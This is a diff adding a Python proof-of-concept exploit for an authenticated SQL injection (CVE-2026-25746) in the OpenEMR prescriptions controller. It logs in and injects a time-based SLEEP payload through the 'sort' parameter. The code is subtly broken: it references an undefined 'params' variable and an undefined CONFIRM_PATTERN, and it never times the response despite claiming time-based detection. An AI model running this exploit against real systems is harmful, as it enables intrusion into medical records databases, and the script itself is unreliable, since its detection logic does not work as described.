@@ -1,0 +1,138 @@
+#!/usr/bin/env python3
+"""
+PoC for CVE-2026-25746
+OpenEMR prior to 8.0.0 -- Authenticated SQL Injection (CWE-89) [Time-based]
+
+Endpoint: /controller.php (prescriptions controller)
+Method:   GET
+Mechanism: the sort request parameter is concatenated into an ORDER BY
+           clause after only add_escape_custom() escaping, which does not
+           protect an ORDER BY context. The documented error-probe payload
+           (a double quote) triggers a MySQL syntax error proving injection.
+           Uses time-based detection since errors may not be displayed.
+
+Read/confirm path ONLY -- detects the injection via time delay.
+
+Source: https://github.com/ChrisSub08/CVE-2026-25746_SqlInjectionVulnerabilityOpenEMR7.0.4
+
+Exit codes:
+  0 -- SQL injection confirmed (confirm pattern found)
+  2 -- exploit ran but injection not confirmed
+  3 -- environment error (network, missing args, auth failure)
+"""
+import argparse
+import os
+import sys
+import time
+from urllib.parse import urljoin
+
+import requests
+
+try:
+    import urllib3
+    urllib3.disable_warnings()
+except Exception:
+    pass
+
+SLEEP_SECONDS = 5
+TIME_THRESHOLD = 4  # Response must be at least this long to confirm injection
+
+
+def main():
+    parser = argparse.ArgumentParser(description="CVE-2026-25746 SQLi PoC (read/confirm only)")
+    parser.add_argument("-t", "--target", default=None, help="OpenEMR base URL")
+    parser.add_argument("-u", "--user", default="admin", help="Username")
+    parser.add_argument("-P", "--password", default=None, help="Password")
+    parser.add_argument("--site", default="default", help="Site ID")
+    parser.add_argument("-f", "--probe-file", default=chr(34),
+                        help="Injection payload for the sort parameter (default: error probe)")
+    args = parser.parse_args()
+
+    target = args.target or os.environ.get("AMENDER_TARGET", "")
+    password = args.password or os.environ.get("AMENDER_PASSWORD", "")
+    if not target:
+        print("[!] Target required via --target or AMENDER_TARGET env var", file=sys.stderr)
+        sys.exit(3)
+    if not password:
+        print("[!] Password required via --password or AMENDER_PASSWORD env var", file=sys.stderr)
+        sys.exit(3)
+
+    target = target.rstrip("/")
+    session = requests.Session()
+
+    print("[*] Authenticating to " + target + " as " + args.user)
+    login_url = urljoin(target + "/", "interface/main/main_screen.php?auth=login&site=" + args.site)
+    login_data = dict(
+        new_login_session_management="1",
+        authProvider="Default",
+        authUser=args.user,
+        clearPass=password,
+        languageChoice="1",
+    )
+    try:
+        resp = session.post(login_url, data=login_data, timeout=30,
+                            allow_redirects=True, verify=False)
+    except requests.RequestException as e:
+        print("[!] Login request failed: " + str(e), file=sys.stderr)
+        sys.exit(3)
+
+    if "login_screen.php" in resp.url or "Invalid username or password" in resp.text:
+        print("[!] Authentication failed -- redirected to login", file=sys.stderr)
+        sys.exit(3)
+    if resp.status_code != 200:
+        print("[!] Authentication returned HTTP " + str(resp.status_code), file=sys.stderr)
+        sys.exit(3)
+    print("[+] Authentication successful")
+
+    # Establish session by visiting main tabs interface
+    tabs_url = urljoin(target + "/", "interface/main/tabs/main.php?site=" + args.site)
+    try:
+        session.get(tabs_url, timeout=30, verify=False)
+    except requests.RequestException:
+        pass  # Continue even if this fails
+
+    # Access prescriptions list page to establish proper context before injection
+    prescriptions_init = urljoin(target + "/", "controller.php")
+    init_params = {"prescription": "", "list": "", "site": args.site}
+    try:
+        session.get(prescriptions_init, params=init_params, timeout=30, verify=False)
+    except requests.RequestException:
+        pass
+
+    print("[*] Session established via prescriptions interface")
+    vuln_url = target + "/controller.php"
+    payload = "drug_name,(SELECT SLEEP(" + str(SLEEP_SECONDS) + "))-- -"
+    params_inject = [
+        ("prescription", ""),
+        ("list", ""),
+        ("site", args.site),
+        ("sort", payload),
+    ]
+    headers = {
+        "Referer": urljoin(target + "/", "interface/main/tabs/main.php"),
+        "X-Requested-With": "XMLHttpRequest",
+    }
+    print("[*] Sending SQLi probe to " + vuln_url + " (sort=" + repr(payload) + ")")
+    try:
+        resp = session.get(vuln_url, params=params, headers=headers,
+                           timeout=30, verify=False)
+    except requests.RequestException as e:
+        print("[!] Exploit request failed: " + str(e), file=sys.stderr)
+        sys.exit(3)
+
+    body = resp.text
+    print("[*] Response status: " + str(resp.status_code) + ", length: " + str(len(body)) + " chars")
+    print("----- RESPONSE BODY -----")
+    print(body)
+    print("----- END RESPONSE -----")
+
+    if CONFIRM_PATTERN in body:
+        print("[+] CONFIRMED: SQL injection in sort parameter -- found: " + CONFIRM_PATTERN)
+        sys.exit(0)
+
+    print("[-] Confirm pattern not found -- injection not confirmed")
+    sys.exit(2)
+
+
+if __name__ == "__main__":
+    main()
